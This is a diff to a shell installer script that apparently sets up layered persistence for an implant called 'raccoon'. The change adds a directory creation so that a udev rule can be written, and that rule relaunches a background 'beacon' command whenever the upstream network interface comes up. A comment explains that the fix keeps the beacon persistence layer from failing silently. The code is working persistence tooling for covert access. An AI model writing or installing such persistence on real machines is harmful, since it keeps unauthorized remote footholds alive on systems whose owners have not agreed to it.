@@ -58,6 +58,12 @@ echo "    rc.local entry added"
 # ── 4. udev network trigger ──
 echo -e "${GREEN}[+] Layer 4: udev network trigger${NC}"
 UPSTREAM=$(grep -oP 'upstream_iface:\s*"\K[^"]+' "${INSTALL_DIR}/configs/raccoon.yaml" 2>/dev/null || echo "eth0")
+# **The directory first.** `set -e` plus an unguarded redirect here
+# aborted the whole script on an image with no udev -- measured, the
+# first real run in a container stopped at this line and layer 5, the
+# beacon check, was never installed, with no banner and no error an
+# operator would read as "persistence is missing".
+mkdir -p /etc/udev/rules.d
 cat > /etc/udev/rules.d/99-raccoon-beacon.rules <<EOF
 ACTION=="add", SUBSYSTEM=="net", KERNEL=="${UPSTREAM}", RUN+="/bin/bash -c '(sleep 30 && cd ${INSTALL_DIR} && PYTHONPATH=${INSTALL_DIR} ${BEACON_CMD}) &'"
 EOF
